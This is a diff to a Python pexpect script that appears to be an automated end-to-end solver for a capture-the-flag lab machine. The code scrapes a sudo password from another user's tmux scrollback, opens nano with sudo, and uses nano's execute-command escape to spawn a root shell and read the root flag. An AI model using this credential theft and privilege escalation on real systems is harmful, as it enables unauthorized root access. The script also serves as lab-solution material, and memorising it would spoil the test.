@@ -3,7 +3,6 @@ import http.cookiejar
 import json
 import os
 import re
-import shlex
 import subprocess
 import time
 import urllib.parse
@@ -90,19 +89,18 @@ try:
             f"(expect_index={result}, before={before!r}, after={after!r})"
         )
 
-    # Nano uses the alternate screen. Suspend it so the primary shell's
-    # tmux history, including the original sudo command, becomes capturable.
+    # The original piped sudo command exits Nano with "Too many errors
+    # from stdin". The password remains visible in the tmux pane history.
     child.sendline(
-        "tmux send-keys -t sadm_session C-t; sleep 0.2; "
-        "tmux send-keys -t sadm_session C-z; sleep 0.2; "
         "tmux display-message -p -t sadm_session '#{pane_current_command}'"
     )
     child.expect(prompt, timeout=12)
     pane_command = child.before
     require(
         re.search(r"\b(bash|sh)\b", pane_command) is not None,
-        f"nano did not suspend to the shell; pane command output={pane_command[-500:]!r}"
+        f"tmux did not return to the sadm shell after piped Nano exited: {pane_command[-500:]!r}"
     )
+
     child.sendline(
         "tmux capture-pane -p -S -1000 -t sadm_session; "
         "printf '\\n__RESET_TMUX_CAPTURE_END__\\n'"
@@ -112,7 +110,7 @@ try:
     child.expect(prompt)
     pane_text = re.sub(r"\s+", " ", pane.replace("\\x00", " "))
     match = re.search(
-        r"echo\s+['\"]?([A-Za-z0-9]+)['\"]?\s+\|\s+sudo\s+-S\s+-p\s+['\"]{2}\s+-v\s+&&\s+sudo\s+-n\s+/usr/bin/nano\s+/etc/firewall\.sh",
+        r"echo\s+['\"]?([A-Za-z0-9]+)['\"]?\s+\|\s+sudo\s+-S\s+nano\s+/etc/firewall\.sh",
         pane_text
     )
     if match is None:
@@ -127,11 +125,7 @@ try:
         )
     sadm_password = match.group(1)
 
-    # Resume the original root-owned nano process after reading its shell history.
-    child.sendline("tmux send-keys -t sadm_session fg C-m")
-    child.expect(prompt, timeout=12)
-
-    # Verify the recovered credential and the exact sudo allowance.
+    # Verify the recovered credential and the original sudo policy.
     child.sendline("sudo -l")
     result = child.expect([r"\[sudo\] password for sadm:", prompt, pexpect.EOF, pexpect.TIMEOUT], timeout=12)
     if result == 0:
@@ -141,91 +135,41 @@ try:
         raise AssertionError(f"sudo -l did not return a prompt (expect_index={result}, output={child.before[-800:]!r})")
     sudo_output = child.before
     require("nano /etc/firewall.sh" in sudo_output, "recovered sadm password did not authorize nano /etc/firewall.sh")
+    require("use_pty" in sudo_output, "sudo policy does not match the original use_pty configuration")
 
-    # The original tmux pane is already running nano as root. Verify the
-    # process identity, then use that exact editor to read the Root Flag.
+    # Re-open Nano from the interactive rlogin terminal. Unlike the original
+    # tmux pipeline, this gives Nano a live terminal after sudo authentication.
+    child.sendline("sudo /usr/bin/nano /etc/firewall.sh")
+    result = child.expect([
+        r"\[sudo\] password for sadm:",
+        r"GNU nano",
+        pexpect.EOF,
+        pexpect.TIMEOUT
+    ], timeout=12)
+    if result == 0:
+        child.sendline(sadm_password)
+        child.expect(r"GNU nano", timeout=12)
+    elif result != 1:
+        raise AssertionError(
+            f"interactive sudo nano did not open (expect_index={result}, output={child.before[-1000:]!r})"
+        )
+
+    # Original GTFO path: Ctrl+R -> Ctrl+X -> reset; sh 1>&0 2>&0.
+    child.sendcontrol("r")
+    child.expect(r"File to insert", timeout=12)
+    child.sendcontrol("x")
+    child.expect(r"Command to execute:", timeout=12)
+    child.sendline("reset; sh 1>&0 2>&0")
+    time.sleep(1.0)
+
     child.sendline(
-        "ps -eo uid=,comm= | awk '$2 == \"nano\" && $1 == \"0\" "
-        "{ print \"__RESET_ROOT_NANO__\"; found=1 } END { if (!found) exit 1 }'; "
-        "printf '__RESET_NANO_CHECK_END__'"
-    )
-    child.expect(r"__RESET_NANO_CHECK_END__", timeout=12)
-    require("__RESET_ROOT_NANO__" in child.before, "tmux nano process is not running as UID 0")
-    child.expect(prompt)
-
-    # Nano GTFO: Ctrl+R opens Read File; Ctrl+X switches to Execute Command.
-    child.sendline("tmux send-keys -t sadm_session C-r")
-    child.expect(prompt, timeout=12)
-    file_prompt = False
-    for _ in range(20):
-        child.sendline("tmux capture-pane -p -t sadm_session")
-        child.expect(prompt, timeout=12)
-        pane = child.before
-        if "File to insert" in pane:
-            file_prompt = True
-            break
-        time.sleep(0.2)
-    require(file_prompt, "root nano did not open the Read File prompt")
-
-    child.sendline("tmux send-keys -t sadm_session C-x")
-    child.expect(prompt, timeout=12)
-    command_prompt = False
-    for _ in range(20):
-        child.sendline("tmux capture-pane -p -t sadm_session")
-        child.expect(prompt, timeout=12)
-        pane = child.before
-        if "Command to execute:" in pane:
-            command_prompt = True
-            break
-        time.sleep(0.2)
-    require(command_prompt, "Ctrl+R followed by Ctrl+X did not open Nano's Execute Command prompt")
-
-    # Keep the original Nano escape command: it must create a shell inside
-    # the root-owned tmux pane, not merely read a protected file in Nano.
-    child.sendline(
-        "tmux send-keys -t sadm_session "
-        + shlex.quote("reset; sh 1>&0 2>&0")
-        + " C-m"
-    )
-    child.expect(prompt, timeout=12)
-    time.sleep(0.8)
-
-    child.sendline("tmux display-message -p -t sadm_session '#{pane_current_command}'")
-    child.expect(prompt, timeout=12)
-    shell_command = child.before
-    require(
-        re.search(r"\b(sh|dash|bash)\b", shell_command) is not None,
-        f"Nano command execution did not leave an interactive shell in the tmux pane: {shell_command[-500:]!r}"
-    )
-
-    root_probe = (
         "printf '__RESET_ROOT_UID__'; id -u; "
         "printf '__RESET_ROOT_FLAG__'; cat /root/root_279e22f8.txt; "
         "printf '__RESET_ROOT_E2E_END__'"
     )
-    child.sendline(
-        "tmux send-keys -t sadm_session "
-        + shlex.quote(root_probe)
-        + " C-m"
-    )
-    child.expect(prompt, timeout=12)
-
-    root_verified = False
-    for _ in range(30):
-        child.sendline("tmux capture-pane -p -S -1000 -t sadm_session")
-        child.expect(prompt, timeout=12)
-        pane = child.before
-        if "__RESET_ROOT_E2E_END__" in pane:
-            root_verified = (
-                "__RESET_ROOT_UID__0" in pane
-                and FLAGS["root"] in pane
-            )
-            break
-        time.sleep(0.2)
-    require(
-        root_verified,
-        "interactive Nano shell did not return UID 0 and the exact Root Flag"
-    )
+    child.expect(r"__RESET_ROOT_UID__0", timeout=12)
+    child.expect(re.escape(FLAGS["root"]), timeout=12)
+    child.expect(r"__RESET_ROOT_E2E_END__", timeout=12)
 
 finally:
     try:
